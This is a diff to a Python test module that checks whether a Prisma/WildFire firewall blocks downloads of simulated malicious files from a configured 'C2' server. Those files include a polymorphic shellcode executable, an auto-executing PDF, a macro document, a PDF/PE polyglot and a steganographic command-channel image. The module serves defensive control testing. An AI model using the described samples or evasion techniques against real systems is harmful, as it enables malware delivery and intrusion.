@@ -1,8 +1,66 @@
 """Advanced WildFire engine tests — verified live URLs only."""
+import hashlib
+import time
+
+import httpx
+
 from app.tester import TestRunner
 import app.config as cfg
 
 LOG = "Monitor > Threat > WildFire Submissions"
+
+
+async def _wf_papt(runner: TestRunner, path: str, timeout: float = 20.0) -> dict:
+    """
+    Download a file from papt.shop and use the arrival check to determine verdict.
+    Resilient to both block-page interception AND silent TCP-level drops by Prisma.
+    """
+    config = cfg.load()
+    c2_base = config.get("papt_c2_url", "http://papt.shop:8081")
+    status_url = config.get("papt_status_url", "http://ec2-51-16-31-120.il-central-1.compute.amazonaws.com:9090")
+    session_id = "wf-" + hashlib.md5(str(time.time()).encode()).hexdigest()[:8]
+    since = time.time()
+
+    url = f"{c2_base}/{path.lstrip('/')}"
+    result = await runner.run_http_test(
+        url,
+        headers={"X-Papt-Session": session_id},
+        timeout=timeout,
+    )
+
+    # If block page was detected directly — already BLOCKED, skip arrival check
+    if result["verdict"] == "BLOCKED":
+        return result
+
+    # Check whether the request arrived at papt.shop
+    # If it did NOT arrive → Prisma blocked it somewhere in the path
+    arrived = None
+    try:
+        async with httpx.AsyncClient(timeout=8.0) as client:
+            r = await client.get(f"{status_url}/api/check/{session_id}?since={since}")
+            data = r.json()
+            if "arrived" in data:
+                arrived = bool(data["arrived"])
+    except Exception:
+        pass
+
+    if arrived is None:
+        result["verdict"] = "UNKNOWN"
+        result["confidence"] = "LOW"
+        result["details"] = "PAPT server unreachable — cannot confirm result. Ensure papt-server is running on EC2."
+    elif not arrived:
+        result["verdict"] = "BLOCKED"
+        result["confidence"] = "HIGH"
+        result["details"] = (
+            f"File download blocked — request never reached PAPT server. "
+            f"Prisma intercepted the connection (URL Filtering / WildFire / IP Defense)."
+        )
+    else:
+        result["verdict"] = "NOT_BLOCKED"
+        result["confidence"] = "HIGH"
+        result["details"] = "File reached PAPT server — Prisma did not block the download. Check WildFire is enabled with inline ML."
+
+    return result
 
 
 TESTS = {
@@ -22,7 +80,7 @@ TESTS = {
         "attack_detail": "Every request generates a new unique PE — WildFire has never seen it before. Contains NOP sled, Windows x64 shellcode prologue, PEB traversal pattern. This tests WildFire's ability to detect NEVER-BEFORE-SEEN malware via behavioral sandbox analysis.",
         "attacker_goal": "Deliver a polymorphic executable that evades hash-based AV.",
         "what_prisma_does": "WildFire submits to sandbox, detonates, detects shellcode behavior, returns MALWARE verdict, blocks download.",
-        "fn": lambda r: r.run_http_test(f"http://{cfg.load().get('papt_server','papt.shop')}:8081/files/test.exe", timeout=20.0),
+        "fn": lambda r: _wf_papt(r, "/files/test.exe", timeout=20.0),
         "severity": "CRITICAL", "log_location": LOG, "expected_threat_name": "WildFire: Unknown Malware (PE)",
         "mitre_id": "T1105", "mitre_name": "Ingress Tool Transfer",
     },
@@ -32,7 +90,7 @@ TESTS = {
         "attack_detail": "Generates a unique PDF with /OpenAction (auto-execute on open), /JS entry containing heap spray payload (CVE-2010-0188 pattern). WildFire must sandbox and detect the auto-execute JavaScript behavior.",
         "attacker_goal": "Deliver a malicious PDF that auto-executes on open.",
         "what_prisma_does": "WildFire opens the PDF in sandbox, observes JavaScript auto-execution and heap spray behavior.",
-        "fn": lambda r: r.run_http_test(f"http://{cfg.load().get('papt_server','papt.shop')}:8081/files/invoice.pdf", timeout=20.0),
+        "fn": lambda r: _wf_papt(r, "/files/invoice.pdf", timeout=20.0),
         "severity": "HIGH", "log_location": LOG, "expected_threat_name": "WildFire: Malicious PDF",
         "mitre_id": "T1204.002", "mitre_name": "User Execution: Malicious File",
     },
@@ -42,7 +100,7 @@ TESTS = {
         "attack_detail": "Generates a macro-enabled Office document with Auto_Open VBA that creates WScript.Shell and allocates a shellcode buffer. WildFire detects the VBA macro behavior in sandbox.",
         "attacker_goal": "Deliver a macro-enabled document that installs a backdoor when opened.",
         "what_prisma_does": "WildFire detonates the Office document, extracts VBA macro, observes WScript.Shell creation.",
-        "fn": lambda r: r.run_http_test(f"http://{cfg.load().get('papt_server','papt.shop')}:8081/files/document.xlsm", timeout=20.0),
+        "fn": lambda r: _wf_papt(r, "/files/document.xlsm", timeout=20.0),
         "severity": "HIGH", "log_location": LOG, "expected_threat_name": "WildFire: VBA Macro Malware",
         "mitre_id": "T1137", "mitre_name": "Office Application Startup",
     },
@@ -52,7 +110,7 @@ TESTS = {
         "attack_detail": "The EICAR test string is THE industry standard for testing AV/sandboxes. Any security product claiming malware detection MUST block EICAR. If this is NOT_BLOCKED, WildFire is not inspecting downloads.",
         "attacker_goal": "Deliver a known malware signature — the simplest possible test.",
         "what_prisma_does": "WildFire blocks EICAR. If NOT_BLOCKED, WildFire configuration needs attention.",
-        "fn": lambda r: r.run_http_test("http://www.eicar.org/download/eicar.com.txt", timeout=15.0),
+        "fn": lambda r: r.run_http_test("https://www.eicar.org/download/eicar.com.txt", timeout=15.0),
         "severity": "CRITICAL", "log_location": LOG, "expected_threat_name": "EICAR-Test-File",
         "mitre_id": "T1105", "mitre_name": "Ingress Tool Transfer",
     },
@@ -85,7 +143,7 @@ TESTS = {
         "attack_detail": "A polyglot file is crafted to satisfy two file format parsers simultaneously: Adobe Reader parses it as a valid PDF (showing an invoice). Windows processes it as a valid PE/MZ executable (runs shellcode). The file passes .pdf extension checks, PDF magic byte `%PDF-` validation, and content-type inspection. Hash-based AV products show BENIGN (new file, no hash). Only sandbox detonation with multi-format analysis reveals the dual nature. This technique was used in Operation ShadowHammer (ASUS supply chain attack) and multiple APT campaigns.",
         "attacker_goal": "Deliver a malicious executable disguised as a PDF invoice — bypasses extension filtering, magic byte validation, and all hash-based detection. Zero AV signatures will ever match a freshly generated polyglot.",
         "what_prisma_does": "WildFire performs multi-format file analysis — it detonates the file as both a PDF (opens in PDF sandbox, checks for JavaScript/actions) and extracts embedded PE structure. Behavioral sandbox catches both the PDF exploit and the PE execution. PA is explicitly trained on polyglot evasion.",
-        "fn": lambda r: r.run_http_test(f"http://{cfg.load().get('papt_server','papt.shop')}:8081/files/invoice-polyglot.pdf", timeout=20.0),
+        "fn": lambda r: _wf_papt(r, "/files/invoice-polyglot.pdf", timeout=20.0),
         "severity": "CRITICAL", "log_location": LOG, "expected_threat_name": "WildFire: Polyglot PDF/PE",
         "mitre_id": "T1027.001", "mitre_name": "Obfuscated Files or Information: Binary Padding",
     },
@@ -95,7 +153,7 @@ TESTS = {
         "attack_detail": "Steganographic C2: malware periodically GETs a PNG image (looks like a corporate logo or banner). Commands are encoded in the least significant bits of the red channel pixels — `0xFC` vs `0xFD` is visually imperceptible but encodes a full byte. No domain reputation check, no URL category, no content signature can flag a valid PNG served from a CDN. Only statistical pixel analysis reveals the encoding. This technique has been used by APT29, Turla, and multiple commercial implants including HAMMERTOSS.",
         "attacker_goal": "Issue commands to malware via GET requests for image files — no suspicious domains, no detectable payload, no network anomalies beyond a periodic PNG download.",
         "what_prisma_does": "WildFire performs content-level analysis of images including statistical pixel distribution anomaly detection. Advanced ATP detects the periodic C2 behavioral pattern (regular GET for the same resource at beacon intervals).",
-        "fn": lambda r: r.run_http_test(f"http://{cfg.load().get('papt_server','papt.shop')}:8081/images/stego.png", timeout=15.0),
+        "fn": lambda r: _wf_papt(r, "/images/stego.png", timeout=15.0),
         "severity": "HIGH", "log_location": LOG, "expected_threat_name": "WildFire: Steganographic C2 Channel",
         "mitre_id": "T1001.002", "mitre_name": "Data Obfuscation: Steganography",
     },
